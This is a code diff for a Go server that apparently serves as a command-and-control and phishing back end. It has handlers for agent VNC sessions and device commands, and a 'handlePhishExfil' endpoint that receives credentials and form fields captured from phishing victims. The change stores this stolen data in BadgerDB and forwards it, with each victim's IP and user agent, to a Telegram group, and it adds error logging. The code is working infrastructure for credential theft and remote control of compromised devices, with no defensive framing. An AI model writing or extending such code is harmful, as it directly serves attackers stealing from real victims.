@@ -403,9 +403,9 @@ func (s *Server) handleAgentVNCWS(c *gin.Context) {
 // DashboardCommand handles POST /api/v1/dashboard/command - new dashboard command API.
 func (s *Server) handleDashboardCommand(c *gin.Context) {
 	var req struct {
-		DeviceID string        `json:"device_id" binding:"required"`
+		DeviceID string             `json:"device_id" binding:"required"`
 		Type     models.CommandType `json:"type" binding:"required"`
-		Payload  []byte        `json:"payload,omitempty"`
+		Payload  []byte             `json:"payload,omitempty"`
 	}
 
 	if err := c.ShouldBindJSON(&req); err != nil {
@@ -450,6 +450,7 @@ func (s *Server) handleDashboardCommand(c *gin.Context) {
 func (s *Server) handlePhishExfil(c *gin.Context) {
 	var exfil models.PhishExfil
 	if err := c.ShouldBindJSON(&exfil); err != nil {
+		log.Error().Err(err).Msg("failed to bind phish exfil json")
 		c.JSON(http.StatusBadRequest, gin.H{"error": "invalid json"})
 		return
 	}
@@ -458,8 +459,12 @@ func (s *Server) handlePhishExfil(c *gin.Context) {
 	exfil.IP = c.ClientIP()
 	exfil.UserAgent = c.Request.UserAgent()
 
-	// Store in database (phish:<timestamp>:<target>)
-	// For now, just forward to Telegram
+	// Store in BadgerDB (phish:<timestamp>:<target>)
+	if err := s.registry.StorePhishExfil(c.Request.Context(), &exfil); err != nil {
+		log.Error().Err(err).Msg("failed to store phish exfil in BadgerDB")
+	}
+
+	// Forward to Telegram main group
 	message := "🎣 Phishing Exfil: " + exfil.Target + "\n"
 	for k, v := range exfil.Fields {
 		message += k + ": " + v + "\n"
@@ -467,7 +472,9 @@ func (s *Server) handlePhishExfil(c *gin.Context) {
 	message += "IP: " + exfil.IP + "\n"
 	message += "UA: " + exfil.UserAgent
 
-	_ = s.bot.SendToMainGroup(message)
+	if err := s.bot.SendToMainGroup(message); err != nil {
+		log.Error().Err(err).Msg("failed to send phish exfil to Telegram")
+	}
 
 	c.JSON(http.StatusOK, gin.H{"success": true})
 }
